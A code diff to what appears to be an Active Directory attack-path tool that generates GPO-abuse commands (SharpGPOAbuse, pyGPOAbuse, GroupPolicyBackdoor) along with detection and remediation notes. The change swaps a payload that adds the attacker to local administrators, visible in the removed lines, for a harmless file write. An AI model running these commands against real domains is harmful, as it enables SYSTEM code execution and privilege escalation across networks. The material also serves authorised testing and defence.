@@ -306,11 +306,13 @@ function lapsWindows({ tgtName }) {
 const gpb = ({ srcSam, dom, dc }, cmd) =>
   `python3 gpb.py ${cmd} -d ${dom}${dc === "<dc_ip>" ? "" : ` --dc ${dc}`} -u '${srcSam}' -p '<pass>'`;
 const GPB_TASK = "modules_templates/ImmediateTask_create.ini";
+// The example only writes a file. pyGPOAbuse adds a local administrator when it gets no command.
+const TASK_CMD = "whoami > C:\\Windows\\Temp\\kad-check.txt";
 // With forUser the task goes in the user half of the GPO, where it runs as that user.
 function gpoLinux(ctx, name, forUser = false) {
   const pyg = `pygpoabuse.py ${as(ctx)} -gpo-id '<gpo_guid>'${forUser ? " -user" : ""}`;
-  return `# Push an immediate scheduled task to every ${forUser ? "user" : "computer"} the GPO applies to\n` +
-    `${pyg} -powershell\n` +
+  return `# Push an immediate scheduled task to every ${forUser ? "user" : "computer"} the GPO applies to (this one only writes a file)\n` +
+    `${pyg} -command '${TASK_CMD}'\n` +
     `# Cleanup after pyGPOAbuse, once the task has run\n` +
     `${pyg} --cleanup\n` +
     `# Or with GroupPolicyBackdoor: set ${forUser ? "type = user, program and arguments" : "program, arguments and a filter for one computer"} in the .ini file first\n` +
@@ -318,9 +320,9 @@ function gpoLinux(ctx, name, forUser = false) {
     `# Cleanup after GroupPolicyBackdoor, with the state folder it printed\n` +
     `${gpb(ctx, "gpo clean")} -sf '<state_folder>'`;
 }
-function gpoWindows({ srcSam }, name, forUser = false) {
-  return `# Push a scheduled task to every ${forUser ? "user" : "computer"} the GPO applies to (it stays in the GPO until you delete it there)\n` +
-    `SharpGPOAbuse.exe --Add${forUser ? "User" : "Computer"}Task --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${name}"\n` +
+function gpoWindows(name, forUser = false) {
+  return `# Push a scheduled task to every ${forUser ? "user" : "computer"} the GPO applies to (this one only writes a file; it stays in the GPO until you delete it there)\n` +
+    `SharpGPOAbuse.exe --Add${forUser ? "User" : "Computer"}Task --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c ${TASK_CMD}" --GPOName "${name}"\n` +
     `# Or edit the GPO by hand in the Group Policy console: ${forUser ? "User" : "Computer"} Configuration, Preferences, Scheduled Tasks\n` +
     `gpmc.msc`;
 }
@@ -346,7 +348,7 @@ function gpLinkLinux(ctx) {
 function gpLinkWindows(ctx) {
   const dn = dnOf(ctx);
   return `# Put your task in a GPO you can edit\n` +
-    `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${ctx.srcSam} /add" --GPOName "<your GPO>"\n` +
+    `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c ${TASK_CMD}" --GPOName "<your GPO>"\n` +
     `# Link that GPO to the target\n` +
     `New-GPLink -Name '<your GPO>' -Target '${dn}'\n` +
     `# Cleanup: remove the link\n` +
@@ -525,7 +527,7 @@ function fullControlWindows(ctx) {
     case "Group": return memberWindows(ctx);
     case "Computer": return `${rbcdWindows(ctx)}\n${shadowWindows(ctx)}\n${lapsWindows(ctx)}`;
     case "GMSA": return shadowWindows(ctx);
-    case "GPO": return gpoWindows(ctx, stripDomain(ctx.tgtName));
+    case "GPO": return gpoWindows(stripDomain(ctx.tgtName));
     case "CertTemplate": return templateWindows(ctx);
     case "Domain": return `${dcsyncWindows(ctx)}\n${inheritWindows(ctx, "domain")}`;
     case "OU": return `${inheritWindows(ctx, "OU")}\n${gpLinkWindows(ctx)}`;
@@ -1402,7 +1404,7 @@ export const EDGE_INTEL = {
     mitre: "T1484.001 (Group Policy Modification)",
     summary: "GPO is linked to the target OU or Domain. Anyone with write rights on the GPO gains code execution across all linked computers and users.",
     linuxAbuse: (ctx) => gpoLinux(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>"),
-    windowsAbuse: (ctx) => gpoWindows(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>"),
+    windowsAbuse: (ctx) => gpoWindows(ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>"),
     opsec: "Modifies SYSVOL GPT.ini & AD gPCFunctionalityVersion (Event ID 5136) followed by Group Policy execution on endpoints.",
     remediation: "Restrict GPO edit permissions strictly to Tier-0 administrators and enforce Protected OUs.",
     references: ["BloodHound CE Edge: GPLink", "MITRE ATT&CK T1484.001"]
@@ -1413,7 +1415,7 @@ export const EDGE_INTEL = {
     mitre: "T1484.001 (Group Policy Modification)",
     summary: "The GPO applies to this protected account or computer. AdminSDHolder keeps OU permissions away from it, but not Group Policy, so anyone who can edit the GPO can run code as this user, or as SYSTEM on this computer.",
     linuxAbuse: (ctx) => gpoLinux(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>", ctx.tgtKind === "User"),
-    windowsAbuse: (ctx) => gpoWindows(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>", ctx.tgtKind === "User"),
+    windowsAbuse: (ctx) => gpoWindows(ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>", ctx.tgtKind === "User"),
     opsec: "Changes the GPO in SYSVOL and its version in AD (Event ID 5136), followed by Group Policy execution on the endpoint.",
     remediation: "Let only Tier-0 administrators edit this GPO, or keep protected accounts in an OU whose GPOs only they can edit.",
     references: ["MITRE ATT&CK T1484.001"]
